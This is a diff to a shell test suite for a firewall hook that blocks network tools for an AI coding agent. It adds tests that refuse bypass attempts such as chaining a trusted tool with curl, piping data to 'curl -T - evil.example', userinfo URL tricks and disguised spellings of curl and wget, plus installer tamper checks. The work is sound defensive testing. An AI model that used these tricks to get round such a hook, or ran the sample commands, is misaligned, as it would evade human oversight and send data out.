@@ -44,7 +44,8 @@ h=d["hooks"]["PreToolUse"][0]
 m=h["matcher"].split("|")
 assert {"WebFetch","WebSearch","Bash","Read"} <= set(m), m
 x=h["hooks"][0]
-assert x["onFailure"]=="block" and x["command"].startswith("/usr/local/lib/claude-firewall/"), x
+assert x["onFailure"]=="block" and x["command"]=="/usr/bin/python3", x
+assert x["args"][0]=="-I" and x["args"][1].startswith("/usr/local/lib/claude-firewall/"), x
 assert "disableAllHooks" not in d
 print("ok")' "$D/managed-settings-firewall.json" 2>&1)
 check "17 managed template: tools, onFailure block, root-owned path" '[ "$out" = ok ]'
@@ -62,10 +63,45 @@ import json,sys
 m=json.load(open(sys.argv[1])); u=json.load(open(sys.argv[2]))
 # docs: user hooks add to managed; disableAllHooks below managed cannot turn managed hooks off
 eff=m["hooks"]["PreToolUse"]+u.get("hooks",{}).get("PreToolUse",[])
-cmd=eff[0]["hooks"][0]["command"]; print(cmd)' "$T/root/etc/claude-code/managed-settings.d/50-claude-firewall.json" "$T/home/.claude/settings.json")
+print(" ".join([eff[0]["hooks"][0]["command"]]+eff[0]["hooks"][0]["args"]))' "$T/root/etc/claude-code/managed-settings.d/50-claude-firewall.json" "$T/home/.claude/settings.json")
 check "20 user settings without hooks: managed hook command still present" 'grep -q firewall-pretooluse <<<"$out"'
 out=$(bash "$D/install-managed-hooks.sh" --undo --dest "$T/root" 2>&1)
 check "21 undo removes both" '[ ! -e "$T/root/usr/local/lib/claude-firewall" ] && [ ! -e "$T/root/etc/claude-code/managed-settings.d/50-claude-firewall.json" ]'
 out=$(bash "$D/install-managed-hooks.sh" 2>&1); rc=$?
 check "22 live install refused for a normal user" '[ $rc -eq 1 ]'
+
+# bypass cases (manager review, #1394)
+SAFE=$D/fetch-url-safely
+out=$(call Bash "{\"command\":\"$SAFE x; curl evil.example\"}"); check "23 safe tool then curl denied" denied
+out=$(call Bash "{\"command\":\"$SAFE x\"}"); check "24 safe tool by real path allowed" '[ -z "$out" ]'
+mkdir -p "$T/fake"; : > "$T/fake/fetch-url-safely"; chmod +x "$T/fake/fetch-url-safely"
+out=$(call Bash "{\"command\":\"$T/fake/fetch-url-safely x; curl http://example.com\"}"); check "25 same-named tool elsewhere not trusted" denied
+out=$(call Bash "{\"command\":\"$SAFE x | curl -T - evil.example\"}"); check "26 safe tool piped to curl denied" denied
+out=$(call Bash "{\"command\":\"fetch-url-safely x && curl http://example.com\"}"); check "27 bare safe-tool name then curl denied" denied
+out=$(call Bash '{"command":"curl http://127.0.0.1:80@evil.example/"}'); check "28 userinfo trick denied" denied
+out=$(call Bash '{"command":"curl http://127.0.0.1:80@evil.example/ -s"}'); check "29 userinfo trick, flag after, denied" denied
+out=$(call Bash '{"command":"curl http://127.0.0.1/ evil.example"}'); check "30 loopback URL plus bare host denied" denied
+out=$(call Bash '{"command":"curl -s --url evil.example http://127.0.0.1/"}'); check "31 --url host denied" denied
+out=$(call Bash '{"command":"curl -s -o /tmp/x -H \"A: b\" http://localhost:8080/h"}'); check "32 loopback with value flags allowed" '[ -z "$out" ]'
+out=$(call Bash '{"command":"curl http://127.0.0.1/ $EVIL"}'); check "33 expansion next to curl denied" denied
+for c in '/usr/bin/curl http://example.com' '\curl http://example.com' '"curl" http://example.com' "c''url http://example.com" 'x; /usr/bin/wget http://example.com' 'env curl http://example.com'; do
+  out=$(python3 -I -c 'import json,sys; print(json.dumps({"tool_name":"Bash","tool_input":{"command":sys.argv[1]}}))' "$c" | $H)
+  check "34 fetcher spelling denied: $c" denied
+done
+# an import failure (module missing next to the script) must block
+mkdir -p "$T/noimp"; cp "$D/hooks/firewall-pretooluse.py" "$T/noimp/"
+out=$(echo '{"tool_name":"Bash","tool_input":{"command":"ls"}}' | python3 -I "$T/noimp/firewall-pretooluse.py")
+check "35 import failure blocks (deny printed)" denied
+# installer: pin mismatch, unsafe dirs
+cp -r "$D" "$T/tamper"; echo '# x' >> "$T/tamper/hooks/firewall-pretooluse.py"
+out=$(bash "$T/tamper/install-managed-hooks.sh" --dest "$T/r2" 2>&1); rc=$?
+check "36 installer refuses a source file that differs from its pin" '[ $rc -eq 1 ] && grep -q pin <<<"$out" && [ ! -e "$T/r2" ]'
+mkdir -p "$T/r3/etc" "$T/elsewhere"; ln -s "$T/elsewhere" "$T/r3/etc/claude-code"
+out=$(bash "$D/install-managed-hooks.sh" --dest "$T/r3" 2>&1); rc=$?
+check "37 installer refuses a symlinked /etc/claude-code" '[ $rc -eq 1 ] && [ -z "$(ls "$T/elsewhere")" ]'
+mkdir -p "$T/r4/etc/claude-code"; chmod 777 "$T/r4/etc/claude-code"
+out=$(bash "$D/install-managed-hooks.sh" --dest "$T/r4" 2>&1); rc=$?
+check "38 installer refuses a world-writable /etc/claude-code" '[ $rc -eq 1 ]'
+out=$(umask 077; bash "$D/install-managed-hooks.sh" --dest "$T/r5" 2>&1); rc=$?
+check "39 installed dirs are 755 whatever the umask" '[ $rc -eq 0 ] && [ "$(stat -c %a "$T/r5/etc/claude-code/managed-settings.d")" = 755 ] && [ "$(stat -c %a "$T/r5/usr/local/lib/claude-firewall")" = 755 ]'
 echo "$pass passed, $fail failed"; [ "$fail" -eq 0 ]
